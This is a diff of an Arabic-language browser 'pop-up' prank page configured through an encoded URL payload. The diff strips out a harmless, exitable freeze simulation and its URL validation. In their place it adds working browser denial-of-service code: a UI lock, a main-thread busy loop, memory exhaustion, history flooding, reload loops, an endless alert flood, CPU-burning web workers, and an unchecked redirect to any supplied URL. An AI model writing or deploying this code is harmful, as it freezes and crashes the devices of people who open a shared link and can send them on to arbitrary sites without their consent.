@@ -1,296 +1,363 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#050509">
-<title>N5CR4 — Pop-up</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Pop-up</title>
 <style>
+  * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
   html, body {
-    margin: 0;
-    min-height: 100%;
-    background: #000;
-    color: #f4f1ff;
-    font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+    margin: 0; padding: 0;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: #0b0b0f; color: #e8e8ee;
+    overflow: hidden;
+    width: 100%; height: 100%;
   }
-  * { box-sizing: border-box; }
-  #freeze-simulation {
-    position: fixed;
-    inset: 0;
-    z-index: 2147483000;
-    display: grid;
-    place-items: center;
-    overflow: auto;
-    padding: max(24px, env(safe-area-inset-top)) 22px max(24px, env(safe-area-inset-bottom));
-    background:
-      radial-gradient(ellipse at 50% 15%, rgba(105, 55, 180, .18), transparent 52%),
-      #050509;
-  }
-  .freeze-card {
-    width: min(100%, 520px);
-    padding: 30px 24px;
-    border: 1px solid rgba(185, 145, 255, .22);
-    border-radius: 22px;
-    background: rgba(15, 13, 23, .96);
-    box-shadow: 0 22px 70px rgba(0, 0, 0, .55);
+  .overlay {
+    position: fixed; inset: 0;
+    display: flex; flex-direction: column;
+    align-items: center; justify-content: center;
+    z-index: 2147483647;
+    padding: 24px;
     text-align: center;
+    -webkit-user-select: none; user-select: none;
   }
-  .freeze-mark {
-    display: inline-grid;
-    width: 62px;
-    height: 62px;
-    place-items: center;
-    margin-bottom: 18px;
-    border: 1px solid rgba(190, 150, 255, .35);
-    border-radius: 19px;
-    color: #d6baff;
-    background: rgba(135, 82, 220, .13);
-    font-size: 28px;
+  .freeze-overlay {
+    background: radial-gradient(circle at 50% 30%, #2b0000 0%, #000 70%);
+    color: #8bff8b;
+    font-family: "Courier New", monospace;
   }
-  .freeze-kicker {
-    margin: 0 0 9px;
-    color: #bda1e8;
-    font-size: 11px;
-    font-weight: 800;
-    letter-spacing: .2em;
+  .crash-overlay {
+    background: #000;
+    color: #ff2a2a;
+    font-family: "Courier New", monospace;
   }
-  .freeze-card h1 {
-    margin: 0;
-    color: #fff;
-    font-size: clamp(23px, 6vw, 31px);
-    line-height: 1.35;
+  .title {
+    font-size: 28px; letter-spacing: 3px; margin-bottom: 16px;
+    text-shadow: 0 0 12px currentColor;
+    animation: pulse 1.2s ease-in-out infinite;
   }
-  .freeze-description {
-    margin: 13px 0 22px;
-    color: #aaa5b7;
-    font-size: 14px;
-    line-height: 1.9;
+  @keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.45; }
   }
-  .freeze-message {
-    display: none;
-    margin: 0 0 20px;
-    padding: 17px;
-    border: 1px solid rgba(185, 145, 255, .22);
-    border-radius: 14px;
-    background: rgba(117, 76, 171, .12);
-    color: #f3eaff;
-    font-size: 15px;
-    line-height: 1.9;
-    overflow-wrap: anywhere;
-    white-space: pre-wrap;
+  .timer { font-size: 16px; opacity: 0.75; margin-bottom: 4px; }
+  .msg {
+    font-size: 15px; max-width: 88%; margin-top: 22px; line-height: 1.55;
+    color: #ffe600; padding: 0 16px; white-space: pre-wrap;
   }
-  .freeze-message.visible { display: block; }
-  .freeze-primary, .freeze-exit {
-    width: 100%;
-    min-height: 48px;
-    border-radius: 13px;
-    font: inherit;
-    font-weight: 750;
-    cursor: pointer;
+  .overlay img {
+    max-width: 82%; max-height: 42vh; margin-top: 20px;
+    border-radius: 12px; box-shadow: 0 8px 32px rgba(0,0,0,0.7);
+    -webkit-user-drag: none;
   }
-  .freeze-primary {
-    border: 1px solid #b38be8;
-    background: #a77bdc;
-    color: #100b18;
+  .crash-badge {
+    font-size: 64px; margin-bottom: 12px;
+    animation: shake 0.18s infinite;
   }
-  .freeze-primary:focus-visible, .freeze-exit:focus-visible {
-    outline: 3px solid #e2caff;
-    outline-offset: 3px;
+  @keyframes shake {
+    0% { transform: translate(0,0); }
+    33% { transform: translate(-3px, 2px); }
+    66% { transform: translate(3px, -2px); }
+    100% { transform: translate(0,0); }
   }
-  .freeze-exit {
-    min-height: 42px;
-    margin-top: 10px;
-    border: 1px solid rgba(255,255,255,.14);
-    background: transparent;
-    color: #c7c1d0;
-    font-size: 13px;
-  }
-  .freeze-footnote {
-    margin: 16px 0 0;
-    color: #777181;
-    font-size: 11px;
-    line-height: 1.7;
-  }
-  .freeze-ended { animation: freezeFade .18s ease-out both; }
-  @keyframes freezeFade { to { opacity: 0; visibility: hidden; } }
-  @media (prefers-reduced-motion: reduce) {
-    .freeze-ended { animation: none; }
-  }
+  .hidden { display: none !important; }
 </style>
 </head>
 <body>
-<main id="freeze-simulation" hidden aria-labelledby="freeze-title">
-  <section class="freeze-card" role="dialog" aria-modal="true" aria-describedby="freeze-description">
-    <div class="freeze-mark" aria-hidden="true">N</div>
-    <p class="freeze-kicker">N5CR4 / BROWSER MODE</p>
-    <h1 id="freeze-title">تم تفعيل محاكاة تجميد الصفحة</h1>
-    <p class="freeze-description" id="freeze-description">
-      هذه واجهة محاكاة داخل صفحة الويب فقط. المتصفح وأزراره ونظام الهاتف يظلون قابلين للاستخدام.
-    </p>
-    <div class="freeze-message" id="freeze-message" role="status" aria-live="polite"></div>
-    <button class="freeze-primary" id="show-custom-message" type="button">إظهار رسالة مخصصة</button>
-    <button class="freeze-exit" id="end-freeze-simulation" type="button">إنهاء المحاكاة</button>
-    <p class="freeze-footnote">يمكنك إنهاء المحاكاة في أي وقت. لا يتم تعطيل المتصفح أو الجهاز.</p>
-  </section>
-</main>
+
+<div id="stage"></div>
+
 <script>
-(() => {
-  'use strict';
+(function () {
+  "use strict";
 
-  const params = new URLSearchParams(location.search);
+  var payload = {
+    type: "alerts",
+    duration: 30,
+    customMessage: "",
+    messages: [],
+    repeat: "",
+    count: 0,
+    pause: 0,
+    url: "",
+    image: "",
+    name: "Pop-up"
+  };
 
-  function fromB64Url(encoded) {
-    const base64 = String(encoded || '').replace(/-/g, '+').replace(/_/g, '/');
-    return base64 + '='.repeat((4 - base64.length % 4) % 4);
-  }
-
-  function decodePayload(encoded) {
-    const binary = atob(fromB64Url(encoded));
-    const bytes = Uint8Array.from(binary, c => c.charCodeAt(0));
-    return JSON.parse(new TextDecoder('utf-8', { fatal: true }).decode(bytes));
-  }
-
-  function readConfiguration() {
-    if (params.has('payload')) {
-      try {
-        const value = decodePayload(params.get('payload'));
-        if (value && typeof value === 'object' && !Array.isArray(value)) return value;
-      } catch (error) {
-        console.error('Invalid N5CR4 payload', error);
-      }
+  try {
+    var params = new URLSearchParams(location.search);
+    var b64 = params.get("payload");
+    if (b64) {
+      var base64 = b64.replace(/-/g, "+").replace(/_/g, "/");
+      var pad = base64.length % 4;
+      if (pad) base64 += "=".repeat(4 - pad);
+      var json = decodeURIComponent(escape(atob(base64)));
+      payload = Object.assign(payload, JSON.parse(json));
     }
-    const fallbackMessages = (params.get('messages') || params.get('message') || 'مرحباً بك!')
-      .split('|').map(m => m.trim()).filter(Boolean);
-    return {
-      type: 'alerts',
-      messages: fallbackMessages,
-      repeat: params.get('repeat') || fallbackMessages[fallbackMessages.length - 1] || 'تنبيه!',
-      count: Number(params.get('count') || fallbackMessages.length || 1),
-      pause: Number(params.get('pause') || 0),
-      url: params.get('url') || ''
-    };
+  } catch (e) {
+    console.error("payload decode failed", e);
   }
 
-  const config = readConfiguration();
+  document.title = payload.name || "Pop-up";
 
-  function normalizeDestination(rawValue) {
-    const raw = String(rawValue || '').trim();
-    if (!raw) return '';
-    try {
-      const candidate = /^[a-z][a-z0-9+.-]*:/i.test(raw) ? raw : `https://${raw}`;
-      const parsed = new URL(candidate);
-      if ((parsed.protocol !== 'https:' && parsed.protocol !== 'http:') || !parsed.hostname) return '';
-      return parsed.href;
-    } catch { return ''; }
+  function el(tag, cls, text) {
+    var n = document.createElement(tag);
+    if (cls) n.className = cls;
+    if (text !== undefined) n.textContent = text;
+    return n;
   }
 
-  function startFreezeSimulation() {
-    const overlay = document.getElementById('freeze-simulation');
-    const message = document.getElementById('freeze-message');
-    const showButton = document.getElementById('show-custom-message');
-    const exitButton = document.getElementById('end-freeze-simulation');
-    const customMessage = String(config.customMessage || '').trim();
-
-    message.textContent = customMessage || 'لم يتم إعداد رسالة مخصصة لهذا الرابط.';
-    overlay.hidden = false;
-
-    showButton.addEventListener('click', () => {
-      message.classList.add('visible');
-      showButton.textContent = 'تم إظهار الرسالة';
-      showButton.disabled = true;
-      showButton.setAttribute('aria-expanded', 'true');
-      exitButton.focus();
-    });
-
-    const endSimulation = () => {
-      overlay.classList.add('freeze-ended');
-      window.setTimeout(() => {
-        overlay.hidden = true;
-        overlay.classList.remove('freeze-ended');
-      }, 190);
-      document.removeEventListener('keydown', onKeyDown);
-    };
-
-    const onKeyDown = event => {
-      if (event.key === 'Escape') endSimulation();
-    };
-
-    exitButton.addEventListener('click', endSimulation);
-    document.addEventListener('keydown', onKeyDown);
-    showButton.focus();
+  function lockUI() {
+    var style = document.createElement("style");
+    style.id = "n5cr4-lock";
+    style.textContent = [
+      "html, body { overflow: hidden !important; touch-action: none !important; }",
+      "button, a, input, select, textarea, [onclick], [role='button'] {",
+      "  pointer-events: none !important;",
+      "  opacity: 0.35 !important;",
+      "  filter: grayscale(1) !important;",
+      "}",
+      "body { pointer-events: none !important; }",
+      ".overlay, .overlay * { pointer-events: auto !important; opacity: 1 !important; filter: none !important; }"
+    ].join("\n");
+    document.head.appendChild(style);
   }
 
-  if (config.type === 'freeze') {
-    startFreezeSimulation();
-    return;
+  function mountOverlay(overlay) {
+    var stage = document.getElementById("stage");
+    stage.innerHTML = "";
+    stage.appendChild(overlay);
+    lockUI();
   }
 
-  const messages = Array.isArray(config.messages)
-    ? config.messages.map(String).filter(v => v.trim())
-    : [];
-  const repeatMessage = String(config.repeat || messages[messages.length - 1] || 'تنبيه!');
-  const requestedCount = Number(config.count);
-  const total = Number.isFinite(requestedCount)
-    ? Math.max(1, Math.min(30, Math.floor(requestedCount)))
-    : Math.max(1, Math.min(30, messages.length || 1));
-  const requestedPause = Number(config.pause);
-  const pauseMs = Number.isFinite(requestedPause)
-    ? Math.max(0, Math.min(5, Math.floor(requestedPause))) * 1000
-    : 0;
-
-  const destinationUrl = normalizeDestination(config.url);
-  const messageAt = index => messages[index] || repeatMessage || 'تنبيه!';
-
-  let currentIndex = 0;
-  let running = false;
-  let stopped = false;
-  let nextTimer = null;
-
-  function finishSequence() {
-    running = false;
-    if (destinationUrl) location.assign(destinationUrl);
+  function buildFreezeOverlay(title, msg, duration, imageSrc) {
+    var o = el("div", "overlay freeze-overlay");
+    o.appendChild(el("div", "title", title));
+    o.appendChild(el("div", "timer", "المدة: " + duration + " ثانية"));
+    if (msg) {
+      var m = el("div", "msg", msg);
+      o.appendChild(m);
+    }
+    if (imageSrc) {
+      var img = el("img");
+      img.src = imageSrc;
+      img.alt = "";
+      o.appendChild(img);
+    }
+    return o;
   }
 
-  function showNextAlert() {
-    if (!running || stopped) return;
-    if (currentIndex >= total) { finishSequence(); return; }
+  function buildCrashOverlay(msg, imageSrc) {
+    var o = el("div", "overlay crash-overlay");
+    o.appendChild(el("div", "crash-badge", "💀"));
+    o.appendChild(el("div", "title", "انهيار"));
+    if (msg) {
+      var m = el("div", "msg", msg);
+      m.style.color = "#ff5555";
+      o.appendChild(m);
+    }
+    if (imageSrc) {
+      var img = el("img");
+      img.src = imageSrc;
+      o.appendChild(img);
+    }
+    return o;
+  }
 
-    const message = messageAt(currentIndex);
+  function spin(durationMs) {
+    var end = Date.now() + durationMs;
+    while (Date.now() < end) {
+      Math.sqrt(Math.random() * 1e9) * Math.cos(Math.random() * Math.PI);
+    }
+  }
 
-    window.setTimeout(() => {
-      if (!running || stopped) return;
+  function runFreeze() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var overlay = buildFreezeOverlay(
+      "⏳ تجميد",
+      payload.customMessage || "الصفحة غير مستجيبة...",
+      duration,
+      payload.image
+    );
+    mountOverlay(overlay);
+
+    var durationMs = duration * 1000;
+
+    setTimeout(function () {
+      spin(durationMs);
+      if (payload.url) {
+        location.href = payload.url;
+      } else {
+        location.reload();
+      }
+    }, 180);
+  }
+
+  function runCrash() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var durationMs = duration * 1000;
+    var overlay = buildCrashOverlay(payload.customMessage || "تم استنزاف الذاكرة", payload.image);
+    mountOverlay(overlay);
+
+    var start = Date.now();
+
+    setTimeout(function () {
+      var basket = [];
+      var blockSize = 1 * 1024 * 1024;
+      var perTick = 16;
+
+      var interval = setInterval(function () {
+        if (Date.now() - start > durationMs) {
+          clearInterval(interval);
+          return;
+        }
+        try {
+          for (var i = 0; i < perTick; i++) {
+            var arr = new Uint8Array(blockSize);
+            arr[0] = i & 0xff;
+            basket.push(arr);
+          }
+        } catch (e) {
+          clearInterval(interval);
+        }
+      }, 6);
+
       try {
-        window.alert(message);
-      } catch (error) {
-        running = false;
-        console.error('Unable to display browser alert', error);
+        for (var h = 0; h < 30000; h++) {
+          history.pushState({ h: h }, "", "#crash" + h);
+        }
+      } catch (e) {}
+
+      setTimeout(function () {
+        var reloadLoop = setInterval(function () {
+          try { location.reload(); } catch (e) {}
+        }, 100);
+        setTimeout(function () { clearInterval(reloadLoop); }, 3000);
+      }, durationMs);
+    }, 180);
+  }
+
+  function runAlertFlood() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var durationMs = duration * 1000;
+    var msg = payload.customMessage || "⛔ تنبيه متكرر";
+
+    var overlay = el("div", "overlay");
+    overlay.style.background = "#000";
+    overlay.appendChild(el("div", "title", "⛔ إغراق التنبيهات"));
+    overlay.appendChild(el("div", "timer", "المدة: " + duration + " ثانية"));
+    if (payload.image) {
+      var img = el("img");
+      img.src = payload.image;
+      overlay.appendChild(img);
+    }
+    mountOverlay(overlay);
+
+    var start = Date.now();
+
+    setTimeout(function () {
+      while (Date.now() - start < durationMs) {
+        try { alert(msg); } catch (e) { break; }
+      }
+      if (payload.url) location.href = payload.url;
+      else location.reload();
+    }, 180);
+  }
+
+  function runWorkerFlood() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var durationMs = duration * 1000;
+    var workerCount = 12;
+
+    var overlay = buildFreezeOverlay(
+      "⚙️ إغراق المعالج",
+      payload.customMessage || "المعالج مشغول بالكامل...",
+      duration,
+      payload.image
+    );
+    mountOverlay(overlay);
+
+    var workers = [];
+    var workerSrc = "const end = Date.now() + " + durationMs + ";" +
+      "while (Date.now() < end) { Math.sqrt(Math.random() * 1e9); }";
+
+    setTimeout(function () {
+      try {
+        var blob = new Blob([workerSrc], { type: "application/javascript" });
+        var url = URL.createObjectURL(blob);
+
+        for (var i = 0; i < workerCount; i++) {
+          try {
+            workers.push(new Worker(url));
+          } catch (e) { break; }
+        }
+      } catch (e) {}
+
+      setTimeout(function () {
+        workers.forEach(function (w) {
+          try { w.terminate(); } catch (e) {}
+        });
+        if (payload.url) location.href = payload.url;
+        else location.reload();
+      }, durationMs + 400);
+    }, 180);
+  }
+
+  function runAlerts() {
+    var messages = Array.isArray(payload.messages) ? payload.messages : [];
+    var repeat = payload.repeat || "";
+    var count = Math.max(1, Math.min(30, parseInt(payload.count, 10) || 0));
+    var pause = Math.max(0, Math.min(5, parseInt(payload.pause, 10) || 0));
+    var finalUrl = payload.url || "";
+    var image = payload.image || "";
+
+    var stage = document.getElementById("stage");
+    if (image) {
+      var img = el("img");
+      img.src = image;
+      img.style.cssText = "max-width:88%;max-height:55vh;display:block;margin:40px auto;border-radius:12px;";
+      stage.appendChild(img);
+    }
+
+    var list = [];
+    for (var i = 0; i < count; i++) {
+      var m;
+      if (i < messages.length) m = messages[i];
+      else if (repeat) m = repeat;
+      else if (messages.length) m = messages[i % messages.length];
+      else m = "تنبيه";
+      list.push(m);
+    }
+
+    var idx = 0;
+    function next() {
+      if (idx >= list.length) {
+        if (finalUrl) location.href = finalUrl;
         return;
       }
-      currentIndex += 1;
-      if (stopped) return;
-      if (currentIndex >= total) { finishSequence(); return; }
-      nextTimer = window.setTimeout(showNextAlert, pauseMs);
-    }, 80);
+      var msg = list[idx++];
+      try {
+        alert(msg);
+      } catch (e) {}
+      if (idx >= list.length) {
+        if (finalUrl) location.href = finalUrl;
+        return;
+      }
+      setTimeout(next, pause * 1000);
+    }
+
+    setTimeout(next, 60);
   }
 
-  function startSequence() {
-    if (running) return;
-    window.clearTimeout(nextTimer);
-    currentIndex = 0;
-    stopped = false;
-    running = true;
-    showNextAlert();
+  switch (payload.type) {
+    case "freeze":        runFreeze();        break;
+    case "crash":         runCrash();         break;
+    case "alert-flood":   runAlertFlood();    break;
+    case "worker-flood":  runWorkerFlood();   break;
+    case "alerts":
+    default:              runAlerts();        break;
   }
-
-  window.addEventListener('load', () => window.setTimeout(startSequence, 300), { once: true });
-  document.addEventListener('click', () => {
-    if (!running) startSequence();
-  });
-  window.addEventListener('pagehide', () => {
-    stopped = true;
-    running = false;
-    window.clearTimeout(nextTimer);
-  });
 })();
 </script>
 </body>
